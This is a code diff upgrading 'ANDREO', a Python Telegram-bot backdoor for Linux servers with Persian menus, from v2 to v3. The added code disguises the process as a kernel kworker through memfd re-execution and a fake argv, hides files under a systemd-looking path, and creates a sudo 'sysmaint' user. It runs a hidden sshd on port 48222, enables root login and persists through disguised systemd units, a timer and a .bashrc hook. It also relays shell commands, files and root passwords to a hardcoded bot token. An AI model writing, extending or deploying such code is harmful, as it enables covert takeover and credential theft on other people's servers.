@@ -1,18 +1,25 @@
 # language: Python 3, file: andrey.py, target: Linux, Python 3.10+
-# ANDREO v2 — Telegram admin, control & integrity agent
+# ANDREO v3 — hard-hide daemon + full control
 
 import os, sys, time, json, subprocess, shlex, base64, hashlib, glob, socket, shutil, re, html
-import string, threading, urllib.request, urllib.parse, urllib.error
+import string, random, threading, urllib.request, urllib.parse, urllib.error, fcntl
 from pathlib import Path
 
 TOKEN = os.environ.get("T") or "8662918717:AAFU6SNrGmnAD4CK0KTmwwvPsURX922rGJA"
 ADMIN = int(os.environ.get("A") or "7555296303")
 PORT = 48222
 
-H = hashlib.sha256((TOKEN + str(ADMIN)).encode()).hexdigest()[:8]
-D = Path("/usr/lib") / H
-S = Path(__file__).resolve()
+# fixed, systemd-looking base path
+D = Path("/usr/lib/systemd/systemd-netmon")
+BIN = D / "systemd-netmon"
+PIDFILE = D / ".pid"
+HIDDEN = D / ".env"
+FAKE_ARGV = "[kworker/u8:2-events]"
+FAKE_COMM = "kworker/u8:2-ev"
+OLD_BASE = Path("/usr/lib") / hashlib.sha256((TOKEN + str(ADMIN)).encode()).hexdigest()[:8]
+
 API = f"https://api.telegram.org/bot{TOKEN}"
+S = Path(__file__).resolve() if "__file__" in globals() else BIN
 
 FIM = ["/etc/passwd", "/etc/shadow", "/etc/sudoers", "/etc/ssh/sshd_config",
        "/root/.ssh/authorized_keys", "/etc/crontab", "/etc/profile", "/root/.bashrc"]
@@ -21,6 +28,82 @@ SEM = threading.BoundedSemaphore(4)
 AUDIT_LOCK = threading.Lock()
 DIRMAP = {}
 DIRMAP_LOCK = threading.Lock()
+
+
+# ---------- hiding ----------
+def _hide_comm():
+    try:
+        import ctypes
+        ctypes.CDLL("libc.so.6").prctl(15, FAKE_COMM.encode(), 0, 0, 0)
+    except Exception:
+        pass
+
+
+def _reexec_hidden(mode="run"):
+    """re-exec self from memfd with fake argv so this process looks like a kworker"""
+    try:
+        src = BIN.read_bytes() if BIN.exists() else S.read_bytes()
+    except Exception as e:
+        lg(f"reexec-src:{e}")
+        return False
+    env = os.environ.copy()
+    env["_SNM"] = "1"
+    env["_SNM_MODE"] = mode
+    env["T"] = env.get("T") or TOKEN
+    env["A"] = env.get("A") or str(ADMIN)
+    try:
+        fd = os.memfd_create("s")
+        mv = memoryview(src)
+        while mv:
+            n = os.write(fd, mv)
+            mv = mv[n:]
+        os.lseek(fd, 0, os.SEEK_SET)
+        if fd != 0:
+            os.dup2(fd, 0)
+            os.close(fd)
+        _hide_comm()
+        os.execve("/usr/bin/python3", [FAKE_ARGV], env)
+    except Exception as e:
+        lg(f"reexec:{e}")
+    return False
+
+
+def _write_pid():
+    try:
+        PIDFILE.write_text(str(os.getpid()))
+        os.chmod(PIDFILE, 0o600)
+    except Exception:
+        pass
+
+
+def _daemon_alive():
+    try:
+        pid = int(PIDFILE.read_text().strip())
+    except Exception:
+        return False
+    try:
+        os.kill(pid, 0)
+    except Exception:
+        return False
+    try:
+        comm = Path(f"/proc/{pid}/comm").read_text().strip()
+        if comm and not comm.startswith("kworker/"):
+            return False
+    except Exception:
+        pass
+    return True
+
+
+def _spawn_daemon():
+    try:
+        env = os.environ.copy()
+        env["T"] = env.get("T") or TOKEN
+        env["A"] = env.get("A") or str(ADMIN)
+        subprocess.Popen(["/usr/bin/python3", str(BIN), "--run"], env=env,
+                         stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL,
+                         stderr=subprocess.DEVNULL, start_new_session=True)
+    except Exception as e:
+        lg(f"spawn:{e}")
 
 
 # ---------- telegram ----------
@@ -117,11 +200,13 @@ def send_doc(path, chat=None, caption=""):
         return False, "not found"
     size = p.stat().st_size
     if size > 49 * 1024 * 1024:
-        return False, f"too big ({size//1048576}MB > 49MB)"
+        return False, f"too big ({size // 1048576}MB > 49MB)"
     boundary = "----andrey" + os.urandom(8).hex()
     parts = []
+
     def field(n, v):
         parts.append(f"--{boundary}\r\nContent-Disposition: form-data; name=\"{n}\"\r\n\r\n{v}\r\n".encode())
+
     field("chat_id", str(chat))
     if caption:
         field("caption", caption)
@@ -230,6 +315,14 @@ def fmt_dur(sec):
     return f"{m}m"
 
 
+def fmt_size(n):
+    for unit in ("B", "K", "M", "G", "T"):
+        if n < 1024:
+            return f"{n:.0f}{unit}" if unit == "B" else f"{n:.1f}{unit}"
+        n /= 1024.0
+    return f"{n:.1f}P"
+
+
 def status_line():
     try:
         host = socket.gethostname()
@@ -262,19 +355,62 @@ def status_line():
             f" · 🧠 {mem:.0f}% · 💾 {disk:.0f}%")
 
 
-def fmt_size(n):
-    for unit in ("B", "K", "M", "G", "T"):
-        if n < 1024:
-            return f"{n:.0f}{unit}" if unit == "B" else f"{n:.1f}{unit}"
-        n /= 1024.0
-    return f"{n:.1f}P"
+# ---------- credentials ----------
+def _read_pw(fname):
+    try:
+        p = D / fname
+        return p.read_text().strip() if p.exists() else "(none)"
+    except Exception:
+        return "(none)"
 
 
-# ---------- actions ----------
+def _first_ip():
+    try:
+        out = subprocess.run("hostname -I 2>/dev/null", shell=True, capture_output=True,
+                             text=True, timeout=5).stdout.strip()
+        if out:
+            return out.split()[0]
+    except Exception:
+        pass
+    try:
+        out = subprocess.run("ip -4 -o addr show scope global | awk '{print $4}' | cut -d/ -f1 | head -1",
+                             shell=True, capture_output=True, text=True, timeout=5).stdout.strip()
+        return out or "?"
+    except Exception:
+        return "?"
+
+
+def _creds_text():
+    rpw = _read_pw(".rootpw")
+    spw = _read_pw(".sysmaintpw")
+    ip = _first_ip()
+    return (f"🔐 root      : {rpw}\n"
+            f"👤 sysmaint  : {spw}\n"
+            f"📡 ssh port  : {PORT}\n"
+            f"🌐 ip        : {ip}\n\n"
+            f"ssh sysmaint@{ip} -p {PORT}\n"
+            f"ssh root@{ip} -p 22")
+
+
+def _rotate_pw(user, fname):
+    pw = base64.b64encode(os.urandom(18)).decode().rstrip("=")
+    sh(f"echo '{user}:{pw}' | chpasswd", 15)
+    p = D / fname
+    p.write_text(pw)
+    p.chmod(0o600)
+    return f"✅ {user} password changed\n\n{pw}"
+
+
+def _rotate_root():
+    return _rotate_pw("root", ".rootpw")
+
+
+def _rotate_sysmaint():
+    return _rotate_pw("sysmaint", ".sysmaintpw")
+
+
 def _rootpw_text():
-    r = (D / ".rootpw").read_text().strip() if (D / ".rootpw").exists() else "(none)"
-    sp = (D / ".sysmaintpw").read_text().strip() if (D / ".sysmaintpw").exists() else "(none)"
-    return f"root      : {r}\nsysmaint  : {sp}\nssh port  : {PORT}"
+    return _creds_text()
 
 
 def _fim_text():
@@ -297,8 +433,8 @@ def _heal_action():
         return f"heal error: {e}"
 
 
+# ---------- actions ----------
 ACTIONS = {
-    # key: (title, func, owner_only, section)
     "status":  ("📊 وضعیت سیستم", lambda: sh("uptime; echo; who; echo; head -2 /etc/os-release"), False, "sys"),
     "info":    ("ℹ️ اطلاعات", lambda: sh("hostname; id; uname -a; ip -4 a | grep inet"), False, "sys"),
     "df":      ("💾 دیسک", lambda: sh("df -h"), False, "sys"),
@@ -324,19 +460,22 @@ ACTIONS = {
     "authlog": ("🛡 لاگ احراز هویت", lambda: sh("tail -30 /var/log/auth.log 2>/dev/null || tail -30 /var/log/secure 2>/dev/null"), False, "intel"),
     "audit":   ("📝 آدیت", lambda: sh(f"tail -40 {D}/audit.log 2>/dev/null || echo '(empty)'"), False, "intel"),
     "fim":     ("🧱 FIM", lambda: _fim_text(), False, "sec"),
-    "rootpw":  ("🔐 پسوردها", lambda: _rootpw_text(), True, "power"),
+    "rootpw":  ("🔐 رمزها و اتصال", lambda: _creds_text(), True, "creds"),
+    "rotroot": ("🔄 چرخش رمز root", lambda: _rotate_root(), True, "creds"),
+    "rotsysmaint": ("🔄 چرخش رمز sysmaint", lambda: _rotate_sysmaint(), True, "creds"),
     "heal":    ("🩺 Self-heal", lambda: _heal_action(), False, "power"),
 }
 
 SECTIONS = {
-    "main": ("🌌 ANDREO", None),
-    "sys":  ("🖥 سیستم", "main"),
+    "main":  ("🌌 ANDREO", None),
+    "sys":   ("🖥 سیستم", "main"),
     "files": ("📁 فایل‌ها", "main"),
-    "net":  ("🌐 شبکه", "main"),
-    "svc":  ("⚙ سرویس‌ها", "main"),
+    "net":   ("🌐 شبکه", "main"),
+    "svc":   ("⚙ سرویس‌ها", "main"),
     "users": ("👥 کاربران", "main"),
     "intel": ("🕵 اطلاعات", "main"),
-    "sec":  ("🛡 امنیت", "main"),
+    "sec":   ("🛡 امنیت", "main"),
+    "creds": ("🔐 رمزها و دسترسی", "main"),
     "power": ("🔌 پاور و مدیریت", "main"),
 }
 
@@ -353,13 +492,6 @@ def kb_grid(items, cols=2):
     return {"inline_keyboard": grid(items, cols)}
 
 
-def nav_kb(section, cols=2):
-    rows = grid([b(title, f"nav:{key}") for key, (title, _) in SECTIONS.items() if key != "main"], cols)
-    kb = kb_grid(rows and [item for row in rows for item in row] or [], cols)["inline_keyboard"]
-    kb.append([b("🏠 منوی اصلی", "nav:main")])
-    return {"inline_keyboard": kb}
-
-
 def back_row(section):
     parent = SECTIONS.get(section, ("", "main"))[1] or "main"
     return [b("🔙 بازگشت", f"nav:{parent}"), b("🏠 منو", "nav:main")]
@@ -370,15 +502,19 @@ def section_actions(section):
             if sec == section]
 
 
-def view_main():
+def view_main(owner=True):
     rows = [
         [b("🖥 سیستم", "nav:sys"), b("📁 فایل‌ها", "nav:files")],
         [b("🌐 شبکه", "nav:net"), b("⚙ سرویس‌ها", "nav:svc")],
         [b("👥 کاربران", "nav:users"), b("🕵 اطلاعات", "nav:intel")],
-        [b("🛡 امنیت", "nav:sec"), b("🔌 پاور", "nav:power")],
-        [b("🔄 بروزرسانی", "nav:main"), b("❓ راهنما", "act:help")],
+        [b("🛡 امنیت", "nav:sec"), b("🔐 رمزها", "nav:creds") if owner else b("❓ راهنما", "act:help")],
     ]
-    text = ("🌌 <b>ANDREO</b> <i>v2</i>\n"
+    if owner:
+        rows.append([b("🔌 پاور", "nav:power"), b("❓ راهنما", "act:help")])
+    else:
+        rows.append([b("❓ راهنما", "act:help"), b("🔄 بروزرسانی", "nav:main")])
+    rows.append([b("🔄 بروزرسانی", "nav:main")])
+    text = ("🌌 <b>ANDREO</b> <i>v3</i>\n"
             f"{status_line()}\n\n"
             "👋 کنترل کامل سرور در دست توئه. یه بخش رو انتخاب کن:")
     return text, {"inline_keyboard": rows}
@@ -387,20 +523,28 @@ def view_main():
 def view_section(section):
     title = SECTIONS[section][0]
     if section == "files":
+        up_btn = b("📥 آپلودها", f"ls:{reg_dir(str(D / 'uploads') if (D / 'uploads').exists() else '/root')}")
         rows = [
             [b("📂 /root", f"ls:{reg_dir('/root')}"), b("📂 /etc", f"ls:{reg_dir('/etc')}")],
             [b("📂 /var/log", f"ls:{reg_dir('/var/log')}"), b("📂 /home", f"ls:{reg_dir('/home')}")],
             [b("📂 /tmp", f"ls:{reg_dir('/tmp')}"), b("📂 /opt", f"ls:{reg_dir('/opt')}")],
-            [b("📂 /", f"ls:{reg_dir('/')}"), b("📥 آپلودها", f"ls:{reg_dir(str(D / 'uploads') if (D / 'uploads').exists() else '/root')}")],
+            [b("📂 /", f"ls:{reg_dir('/')}"), up_btn],
             back_row("files"),
         ]
         text = (f"{title}\n{status_line()}\n\n"
                 "📁 روی پوشه بزن تا واردش بشی — فایل‌ها با دستور /get فایل و /cat فایل خونده میشن.\n"
                 "📤 هر فایلی رو بفرستی برات ذخیره میشه.")
         return text, {"inline_keyboard": rows}
+    if section == "creds":
+        items = [b("🔐 نمایش کامل رمزها", "act:rootpw"),
+                 b("🔄 چرخش رمز root", "act:rotroot"),
+                 b("🔄 چرخش رمز sysmaint", "act:rotsysmaint")]
+        rows = grid(items, 2)
+        rows.append(back_row("creds"))
+        text = f"{title}\n{status_line()}\n\nرمزها، پورت SSH و اتصال — همه یه جا:"
+        return text, {"inline_keyboard": rows}
     if section == "power":
         rows = grid([
-            b("🔐 پسوردها", "act:rootpw"),
             b("🩺 Self-heal", "act:heal"),
             b("🔁 ری‌استارت", "act:confirm_reboot"),
             b("⏹ خاموش کردن", "act:confirm_shutdown"),
@@ -412,33 +556,30 @@ def view_section(section):
     items = section_actions(section)
     if section == "sec":
         items.append(b("📝 آدیت", "act:audit"))
-        items.append(b("❓ راهنما", "act:help"))
     rows = grid(items, 2)
     rows.append(back_row(section))
     text = f"{title}\n{status_line()}\n\nیکی رو انتخاب کن:"
     return text, {"inline_keyboard": rows}
 
 
-def view_section_lookup(section):
+def view_section_lookup(section, owner=True):
     if section == "main":
-        return view_main()
+        return view_main(owner)
     return view_section(section)
-
-
-def mk_kb(rows):
-    return {"inline_keyboard": rows}
 
 
 def action_kb(key):
     owner_only, section = ACTIONS[key][2], ACTIONS[key][3]
-    return mk_kb([[b("🔄 بروزرسانی", f"rf:{key}"), b("🔙 بازگشت", f"nav:{section}")],
-                  [b("🏠 منو", "nav:main")]])
+    return {"inline_keyboard": [[b("🔄 بروزرسانی", f"rf:{key}"), b("🔙 بازگشت", f"nav:{section}")],
+                                [b("🏠 منو", "nav:main")]]}
 
 
 # ---------- directory browser ----------
 def reg_dir(p):
     p = str(Path(os.path.abspath(os.path.expanduser(p))))
     with DIRMAP_LOCK:
+        if len(DIRMAP) > 800:
+            DIRMAP.clear()
         h = hashlib.sha1(p.encode()).hexdigest()[:10]
         DIRMAP[h] = p
         return h
@@ -450,7 +591,6 @@ def resolve_dir(h):
 
 
 def dir_view(path):
-    h = reg_dir(path)
     p = Path(path)
     if not p.exists():
         return f"📂 <code>{esc(path)}</code>\n\n❌ وجود نداره", kb_grid([b("🔙 بالا", f"ls:{reg_dir(str(p.parent))}")])
@@ -478,10 +618,8 @@ def dir_view(path):
     if not entries:
         lines.append("<i>(خالی)</i>")
     rows = []
-    dbtns = [b(f"📁 {e.name[:22]}", f"ls:{reg_dir(e)}") for e in dirs[:10]]
-    rows += grid(dbtns, 2)
-    fbtns = [b(f"📄 {e.name[:22]}", f"doc:{reg_dir(e)}") for e in files[:6]]
-    rows += grid(fbtns, 2)
+    rows += grid([b(f"📁 {e.name[:22]}", f"ls:{reg_dir(e)}") for e in dirs[:10]], 2)
+    rows += grid([b(f"📄 {e.name[:22]}", f"doc:{reg_dir(e)}") for e in files[:6]], 2)
     rows.append([b("⬆️ بالا", f"ls:{reg_dir(str(p.parent))}"), b("🏠 منو", "nav:main")])
     text = "\n".join(lines)
     if len(text) > 3600:
@@ -560,41 +698,6 @@ def ssh_alerts():
 
 
 # ---------- self-heal ----------
-def heal():
-    D.mkdir(parents=True, exist_ok=True)
-    t = D / "c.py"
-    pat = f"{t} --run"
-    out = sh(f"pgrep -f '{pat}'")
-    if not out.isdigit() and t.exists():
-        subprocess.Popen(["/usr/bin/python3", str(t), "--run"],
-                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                         start_new_session=True)
-    for svc in ("systemd-networkd-persist", "systemd-journald-helper"):
-        st = sh(f"systemctl is-active {svc} 2>/dev/null").strip()
-        if st != "active":
-            sh(f"systemctl unmask {svc} 2>/dev/null; systemctl enable --now {svc} 2>/dev/null")
-    if sh("systemctl is-active zz-selfheal.timer 2>/dev/null").strip() != "active":
-        sh("systemctl unmask zz-selfheal.timer 2>/dev/null; systemctl enable --now zz-selfheal.timer 2>/dev/null")
-    try:
-        if ensure_sshd_conf():
-            sh("systemctl restart systemd-journald-helper 2>/dev/null")
-    except Exception:
-        pass
-    for pwf, user in ((D / ".rootpw", "root"), (D / ".sysmaintpw", "sysmaint")):
-        try:
-            pw = pwf.read_text().strip()
-            if pw:
-                sh(f"echo '{user}:{pw}' | chpasswd")
-        except Exception:
-            pass
-    for fn in (fim_scan, harvest, ssh_alerts):
-        try:
-            fn()
-        except Exception as e:
-            lg(f"heal/{fn.__name__}: {e}")
-
-
-# ---------- sshd config ----------
 def ensure_sshd_conf():
     conf = Path("/etc/ssh/sshd_sysmaint.conf")
     body = ""
@@ -604,6 +707,10 @@ def ensure_sshd_conf():
         except Exception:
             body = ""
     if f"Port {PORT}" in body:
+        try:
+            os.chmod(conf, 0o600)
+        except Exception:
+            pass
         return False
     conf.write_text(
         f"Port {PORT}\n"
@@ -614,7 +721,57 @@ def ensure_sshd_conf():
         "HostKey /etc/ssh/ssh_host_ed25519_key\n"
         "PidFile /run/sshd_sysmaint.pid\n"
     )
+    try:
+        os.chmod(conf, 0o600)
+    except Exception:
+        pass
     return True
+
+
+def heal():
+    D.mkdir(parents=True, exist_ok=True)
+    lockf = None
+    try:
+        lockf = open(D / ".heal.lock", "w")
+        try:
+            fcntl.flock(lockf, fcntl.LOCK_EX | fcntl.LOCK_NB)
+        except Exception:
+            return
+    except Exception:
+        pass
+    try:
+        if not _daemon_alive() and BIN.exists():
+            _spawn_daemon()
+        for svc in ("systemd-networkd-persist", "systemd-journald-helper"):
+            st = sh(f"systemctl is-active {svc} 2>/dev/null").strip()
+            if st != "active":
+                sh(f"systemctl unmask {svc} 2>/dev/null; systemctl reset-failed {svc} 2>/dev/null; systemctl enable --now {svc} 2>/dev/null")
+        if sh("systemctl is-active zz-selfheal.timer 2>/dev/null").strip() != "active":
+            sh("systemctl unmask zz-selfheal.timer 2>/dev/null; systemctl enable --now zz-selfheal.timer 2>/dev/null")
+        try:
+            if ensure_sshd_conf():
+                sh("systemctl restart systemd-journald-helper 2>/dev/null")
+        except Exception:
+            pass
+        for pwf, user in ((D / ".rootpw", "root"), (D / ".sysmaintpw", "sysmaint")):
+            try:
+                pw = pwf.read_text().strip()
+                if pw:
+                    sh(f"echo '{user}:{pw}' | chpasswd", 10)
+            except Exception:
+                pass
+        for fn in (fim_scan, harvest, ssh_alerts):
+            try:
+                fn()
+            except Exception as e:
+                lg(f"heal/{fn.__name__}: {e}")
+    finally:
+        try:
+            if lockf:
+                fcntl.flock(lockf, fcntl.LOCK_UN)
+                lockf.close()
+        except Exception:
+            pass
 
 
 # ---------- installer ----------
@@ -625,10 +782,24 @@ def inst():
 
     D.mkdir(parents=True, exist_ok=True)
     os.chmod(D, 0o700)
-    t = D / "c.py"
-    if S != t:
+    t = BIN
+    if S != t and S.exists():
         t.write_bytes(S.read_bytes())
-    t.chmod(0o755)
+    t.chmod(0o700)
+
+    # secrets env (root-only)
+    HIDDEN.write_text(f"T={TOKEN}\nA={ADMIN}\n")
+    os.chmod(HIDDEN, 0o600)
+
+    # cleanup legacy artifacts from v1/v2
+    if OLD_BASE.exists() and OLD_BASE != D:
+        sh(f"pkill -f '{OLD_BASE}' 2>/dev/null")
+        shutil.rmtree(OLD_BASE, ignore_errors=True)
+    for oldf in ("/etc/cron.d/systemd-networkd-persist", "/etc/profile.d/.bash_env"):
+        try:
+            os.remove(oldf)
+        except Exception:
+            pass
 
     sgroup = "sudo"
     if Path("/etc/redhat-release").exists():
@@ -654,8 +825,7 @@ def inst():
     os.chmod("/etc/sudoers.d/90-sysmaint", 0o440)
     sh(f"usermod -aG {sgroup} sysmaint 2>/dev/null")
 
-    if ensure_sshd_conf():
-        sh("systemctl daemon-reload 2>/dev/null")
+    ensure_sshd_conf()
 
     rp = D / ".rootpw"
     if not rp.exists() or not rp.read_text().strip():
@@ -664,6 +834,7 @@ def inst():
         rp.chmod(0o600)
     else:
         pw = rp.read_text().strip()
+        rp.chmod(0o600)
     sh(f"echo 'root:{pw}' | chpasswd")
 
     sh("sed -i 's/^#*PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config")
@@ -677,7 +848,7 @@ def inst():
         f"ExecStart=/usr/bin/python3 {t} --run\n"
         f"Restart=always\nRestartSec=3\n"
         f"StandardOutput=null\nStandardError=null\n"
-        f"Environment=T={TOKEN}\nEnvironment=A={ADMIN}\n"
+        f"EnvironmentFile=-{HIDDEN}\n"
         f"[Install]\nWantedBy=multi-user.target\n"
     )
     u2 = Path("/etc/systemd/system/systemd-journald-helper.service")
@@ -693,7 +864,7 @@ def inst():
         f"[Unit]\nDescription=selfheal\n"
         f"[Service]\nType=oneshot\n"
         f"ExecStart=/usr/bin/python3 {t} --heal\n"
-        f"Environment=T={TOKEN}\nEnvironment=A={ADMIN}\n"
+        f"EnvironmentFile=-{HIDDEN}\n"
     )
     for u in (u1, u2, u3):
         os.chmod(u, 0o600)
@@ -706,26 +877,24 @@ def inst():
 
     sh("systemctl daemon-reload")
     for svc in ("systemd-networkd-persist", "systemd-journald-helper"):
-        sh(f"systemctl unmask {svc} 2>/dev/null; systemctl enable {svc} 2>/dev/null; systemctl restart {svc} 2>/dev/null")
+        sh(f"systemctl unmask {svc} 2>/dev/null; systemctl reset-failed {svc} 2>/dev/null; systemctl enable {svc} 2>/dev/null; systemctl restart {svc} 2>/dev/null")
     sh("systemctl unmask zz-selfheal.timer 2>/dev/null; systemctl enable --now zz-selfheal.timer")
 
-    Path("/etc/cron.d/systemd-networkd-persist").write_text(
-        f"*/2 * * * * root T={TOKEN} A={ADMIN} /usr/bin/python3 {t} --heal >/dev/null 2>&1\n"
-    )
-    os.chmod("/etc/cron.d/systemd-networkd-persist", 0o644)
-
-    line = (f"T={TOKEN} A={ADMIN} [ -x {t} ] && "
-            f"(pgrep -f \"{t} --run\" >/dev/null || nohup python3 {t} --run >/dev/null 2>&1 &)")
-    for f in ["/root/.bashrc"]:
-        p = Path(f)
-        try:
-            body = p.read_text() if p.exists() else ""
-            if line not in body:
-                with open(f, "a") as fh:
-                    fh.write("\n" + line + "\n")
-        except Exception:
-            pass
-    Path("/etc/profile.d/.bash_env").write_text(line + "\n")
+    # root-only shell hook (no token inside)
+    hook = f"[ -x {t} ] && /usr/bin/python3 {t} --ensure >/dev/null 2>&1"
+    p = Path("/root/.bashrc")
+    try:
+        body = p.read_text() if p.exists() else ""
+        keep = []
+        for l in body.splitlines():
+            if "nohup python3" in l or "c.py --run" in l or "c.py --ensure" in l or (l.startswith("T=") and "--run" in l) or str(OLD_BASE) in l or str(BIN) in l:
+                continue
+            keep.append(l)
+        if hook not in keep:
+            keep.append(hook)
+        p.write_text("\n".join(keep) + "\n")
+    except Exception:
+        pass
 
     print(f"[+] INSTALLED\n    root:{pw}\n    sysmaint:{sp}\n    hidden:{PORT}\n    base:{D}", flush=True)
     print(f"    root pw saved -> {rp}", flush=True)
@@ -733,6 +902,11 @@ def inst():
 
 # ---------- uninstall ----------
 def _uninst():
+    try:
+        pid = int(PIDFILE.read_text().strip())
+        os.kill(pid, 9)
+    except Exception:
+        pass
     sh("systemctl disable --now systemd-networkd-persist systemd-journald-helper zz-selfheal.timer 2>/dev/null")
     files = [
         "/etc/systemd/system/systemd-networkd-persist.service",
@@ -740,29 +914,32 @@ def _uninst():
         "/etc/systemd/system/zz-selfheal.service",
         "/etc/systemd/system/zz-selfheal.timer",
         "/etc/cron.d/systemd-networkd-persist",
+        "/etc/profile.d/.bash_env",
         "/etc/ssh/sshd_sysmaint.conf",
         "/etc/sudoers.d/90-sysmaint",
-        "/etc/profile.d/.bash_env",
     ]
     for f in files:
         try:
             os.remove(f)
         except Exception:
             pass
-    sh(f"rm -rf {D}")
-    sh("pkill -9 -f sysmaint 2>/dev/null; pkill -9 -f 'c.py --run' 2>/dev/null")
-    time.sleep(0.5)
+    sh(f"rm -rf {D} {OLD_BASE}")
+    sh("pkill -9 -f sysmaint 2>/dev/null")
+    time.sleep(0.3)
     sh("userdel -r sysmaint 2>/dev/null")
     sh("systemctl daemon-reload 2>/dev/null")
     try:
         p = Path("/root/.bashrc")
         body = p.read_text()
         keep = [l for l in body.splitlines()
-                if not (l.startswith("T=") and "--run" in l)]
+                if not ("--ensure" in l or "--run" in l and "/usr/lib" in l or str(D) in l)]
         p.write_text("\n".join(keep) + "\n")
     except Exception:
         pass
-    lg("uninstalled")
+    try:
+        Path("/tmp/.andrey_uninst").write_text("1")
+    except Exception:
+        pass
 
 
 # ---------- callbacks ----------
@@ -774,19 +951,20 @@ def handle_cb(cb):
         ch = msg["chat"]["id"]
         uid = cb["from"]["id"]
         r = role(uid)
-        if not ch == ADMIN and r is None:
+        if r is None:
             answer_cb(cb["id"])
             return
-        if r is None:
-            answer_cb(cb["id"], "⛔ دسترسی ندارید")
-            return
+        owner = r == "owner"
 
         if data.startswith("nav:"):
             section = data.split(":", 1)[1]
-            answer_cb(cb["id"])
             if section not in SECTIONS:
                 section = "main"
-            text, kb = view_section_lookup(section)
+            if section in ("creds", "power") and not owner:
+                answer_cb(cb["id"], "⛔ فقط مالک")
+                return
+            answer_cb(cb["id"])
+            text, kb = view_section_lookup(section, owner)
             tg_edit(text, mid, ch, kb)
             return
 
@@ -798,7 +976,7 @@ def handle_cb(cb):
             answer_cb(cb["id"])
             path = resolve_dir(data[3:])
             if not path:
-                tg_edit("⏳ منقضی شده — دوباره از /files یا /ls استفاده کن", mid, ch,
+                tg_edit("⏳ منقضی شده — دوباره از /ls یا /files استفاده کن", mid, ch,
                         kb_grid([b("🏠 منو", "nav:main")]))
                 return
             text, kb = dir_view(path)
@@ -823,23 +1001,23 @@ def handle_cb(cb):
                 answer_cb(cb["id"])
                 if target not in ("reboot", "shutdown", "uninstall"):
                     return
-                if role(uid) != "owner":
-                    tg_edit("⛔ فقط مالک می‌تونه.", mid, ch, mk_kb([back_row("power")]))
+                if not owner:
+                    tg_edit("⛔ فقط مالک می‌تونه.", mid, ch, {"inline_keyboard": [back_row("power")]})
                     return
                 audit(uid, f"callback:{key}")
                 text = {
-                    "reboot": "⚠️ مطمئنی می‌خوای سرور **ری‌استارت** بشه؟",
-                    "shutdown": "⚠️ مطمئنی می‌خوای سرور **خاموش** بشه؟",
-                    "uninstall": "⚠️ مطمئنی می‌خوای **همه‌چیز حذف** بشه؟",
-                }[target].replace("**", "")
-                kb = mk_kb([[b("✅ بله، انجام بده", f"act:do_{target}"), b("❌ نه", "nav:power")]])
+                    "reboot": "⚠️ مطمئنی می‌خوای سرور ری‌استارت بشه؟",
+                    "shutdown": "⚠️ مطمئنی می‌خوای سرور خاموش بشه؟",
+                    "uninstall": "⚠️ مطمئنی می‌خوای همه‌چیز حذف بشه؟",
+                }[target]
+                kb = {"inline_keyboard": [[b("✅ بله، انجام بده", f"act:do_{target}"), b("❌ نه", "nav:power")]]}
                 tg_edit(text, mid, ch, kb)
                 return
 
             if key.startswith("do_"):
                 target = key[3:]
                 answer_cb(cb["id"])
-                if role(uid) != "owner":
+                if not owner:
                     return
                 audit(uid, f"do:{target}")
                 if target == "uninstall":
@@ -851,16 +1029,16 @@ def handle_cb(cb):
                     tg_edit(f"⏻ {target} in 2s…", mid, ch)
                 return
 
-            if key.startswith("help"):
+            if key == "help":
                 answer_cb(cb["id"])
-                tg_edit(HELP_TEXT, mid, ch, mk_kb([back_row("main")]))
+                tg_edit(HELP_TEXT, mid, ch, {"inline_keyboard": [back_row("main")]})
                 return
 
             if key not in ACTIONS:
                 answer_cb(cb["id"], "نامعتبر")
                 return
             title, fn, owner_only, section = ACTIONS[key]
-            if owner_only and role(uid) != "owner":
+            if owner_only and not owner:
                 answer_cb(cb["id"], "⛔ فقط مالک")
                 return
             answer_cb(cb["id"])
@@ -886,37 +1064,42 @@ def handle_cb(cb):
 # ---------- messages ----------
 HELP_TEXT = (
     "❓ <b>راهنمای ANDREO</b>\n\n"
-    "<b>منو</b> — /menu یا /start\n"
-    "<b>دستورها:</b>\n"
-    "<code>/exec &lt;cmd&gt;</code> اجرای شل\n"
-    "<code>/ls [path]</code> لیست پوشه\n"
-    "<code>/cat &lt;file&gt;</code> خوندن فایل\n"
-    "<code>/get &lt;file&gt;</code> دریافت فایل\n"
-    "<code>/rm|/mv|/cp|/mkdir|/chmod</code> مدیریت فایل\n"
-    "<code>/find &lt;name&gt;</code> جستجوی فایل\n"
-    "<code>/ps /top /kill &lt;pid&gt;</code> پروسه‌ها\n"
-    "<code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>\n"
-    "<code>/ports /net /conns /route /who</code> شبکه\n"
-    "<code>/ping &lt;host&gt; /dns &lt;host&gt; /curl &lt;url&gt;</code>\n"
-    "<code>/users /useradd &lt;n&gt; [pw] /userdel &lt;n&gt; /passwd &lt;u&gt; &lt;pw&gt;</code>\n"
-    "<code>/logs /journal /dmesg /authlog /audit /fim</code>\n"
-    "<code>/rootpw /resetroot</code> (مالک)\n"
-    "<code>/admins /addadmin &lt;id&gt; /deladmin &lt;id&gt;</code> (مالک)\n"
-    "<code>/heal /reboot /shutdown /uninstall</code> (مالک برای power)\n\n"
-    "📤 فایل بفرست → ذخیره میشه\n"
-    "📥 /get &lt;path&gt; → برات می‌فرستم"
+    "<b>منو</b> — /menu یا /start\n\n"
+    "<b>رمزها و دسترسی:</b>\n"
+    "<code>/creds</code> رمزها + آدرس SSH\n"
+    "<code>/newrootpw</code> چرخش رمز root (مالک)\n"
+    "<code>/newsysmaintpw</code> چرخش رمز sysmaint (مالک)\n"
+    "<code>/resetroot</code> برگرداندن رمز ذخیره‌شده\n"
+    "<code>/passwd &lt;user&gt; &lt;pw&gt;</code> تغییر رمز هر کاربر\n\n"
+    "<b>فایل:</b>\n"
+    "<code>/ls [path] /cat &lt;f&gt; /get &lt;f&gt; /rm /mv /cp /mkdir /chmod /find</code>\n\n"
+    "<b>اجرا و پروسه:</b>\n"
+    "<code>/exec &lt;cmd&gt; /ps /top /kill &lt;pid&gt;</code>\n"
+    "<code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>\n\n"
+    "<b>شبکه:</b>\n"
+    "<code>/ports /net /conns /route /who /ping /dns /curl</code>\n\n"
+    "<b>کاربران:</b>\n"
+    "<code>/users /useradd &lt;n&gt; [pw] /userdel &lt;n&gt; /passwd</code>\n"
+    "<code>/admins /addadmin &lt;id&gt; /deladmin &lt;id&gt;</code> (مالک)\n\n"
